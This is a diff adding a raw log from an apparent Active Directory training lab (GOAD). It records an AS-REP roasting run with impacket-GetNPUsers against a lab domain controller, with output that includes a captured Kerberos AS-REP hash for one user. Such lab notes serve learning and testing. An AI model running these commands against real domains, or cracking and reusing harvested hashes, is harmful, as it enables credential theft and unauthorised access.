@@ -1,0 +1,14 @@
+# 2026-06-27T05:47:43-10:00
+# phase: 4.2_initial-access
+# tag:   03_asreproast-essos
+# command: impacket-GetNPUsers -dc-ip 192.168.56.12 -no-pass -usersfile /home/kali/Desktop/GOAD-DOC/4.2_initial-access/_wordlists/users_essos.txt essos.local/
+---
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+[-] User Administrator doesn't have UF_DONT_REQUIRE_PREAUTH set
+[-] User daenerys.targaryen doesn't have UF_DONT_REQUIRE_PREAUTH set
+[-] User viserys.targaryen doesn't have UF_DONT_REQUIRE_PREAUTH set
+[-] User jorah.mormont doesn't have UF_DONT_REQUIRE_PREAUTH set
+[-] User khal.drogo doesn't have UF_DONT_REQUIRE_PREAUTH set
+$krb5asrep$23$missandei@ESSOS.LOCAL:c36cea17e268c7a2d8ad39bb978bec1b$d10bf82ade96ee89e387197b83e9105a61a63b4b14ab7050e8fb662344ec22819a7dd96ca5bde3ea8b75d8d5a97d8cd83ca4f28474b71e867c9dc0079bb4f84d1c8857b44d589181e82e174a39d9850a4f90c48fb8dbbb404a3e2611cd24f0214619ebe25317618b2aeb6d55e9a02a3672b5c742e8c4c531b53dc4c46ddda7f332cd7968d3878e9e31f76bd1fbfe29122bc3433433a1abadd6ad07ef3816d8d0f046e2a0059c2c703a8e4c2865f2aeb9134eaf332702ba6ec87f2080f08471771e085e46001d890d6213574eed047005ac7f6fd26e17181117d7f6f9a3826917912dd4475c22e4bc89d6
+[-] User sql_svc doesn't have UF_DONT_REQUIRE_PREAUTH set
